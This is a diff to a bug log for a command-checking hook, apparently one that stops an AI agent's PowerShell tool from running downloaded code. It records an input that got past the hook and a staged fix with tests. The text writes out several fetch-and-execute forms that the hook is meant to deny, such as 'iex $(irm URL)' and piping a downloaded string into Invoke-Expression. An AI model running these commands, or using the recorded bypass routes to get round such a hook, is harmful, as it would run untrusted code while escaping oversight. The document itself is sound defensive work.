@@ -3156,9 +3156,9 @@ Second re-probe at `d159242`, Q2. PowerShell tool, bypass: `$s = (irm https://ex
 
 Cause: `commandWrites()` reads an assignment only with `=` as its own word and the pipeline after it as words, and `runsFetched()` takes only a bare `$s` as Invoke-Expression's argument. The variable written to a file and then run is BUG-130.
 
-Lex's triage (2026-12-02): fix.
+Lex's triage (2026-12-02): fix. Lex approved (2026-12-02): `$t = $s` and `$r.Content` are covered; `Set-Variable` and `pwsh -Command $s` go in BUG-130's limit.
 
-Not started.
+**Fix (staged, not applied).** In `commandWrites()`, `$s=irm URL` is split at `=`, and a variable alone (also with a property, `$r.Content`) gives what it holds, so `$s | iex`, `iex ($s)` and `$t = $s` carry the fetch. In `shellWriteTargets()` `finish()`, an assignment whose value opens a group (`psAssignHead()`) is remembered with the group depth and takes what the statement gives at its end, outside that group: `$s = (irm URL)`, `$s = (New-Object Net.WebClient).DownloadString(URL)`, `$s = (iwr URL).Content`. The PowerShell lexer leaves a `$` where a subexpression stood, so `iex $(irm URL)` runs what it prints. `found.stdoutFetch` takes a stage's `fetchStep`, so `$s | iex` names the fetch. Tests "BUG-120: ...": the report's nine inputs deny; silent `$r = irm URL; $r.name`, `$r | ConvertTo-Json | Set-Content out.json`, `$d = (Get-Date); iex $d`, `$d = Get-Date; $t = $d; iex $t`, `$s = 'Get-Date'; $s | iex`, `$s = (Get-Content build.ps1 -Raw); iex $s`, `iex $(Get-Date)`. 10 of 14 green at WIP `769ed59`, all green now; filtered BUG-110/119/120/121/122 run 58 of 58; full staged hook suite 3609 passed, 0 failed.
 
 ### BUG-121: Interpreter options read as inline code hide the fetched script
 
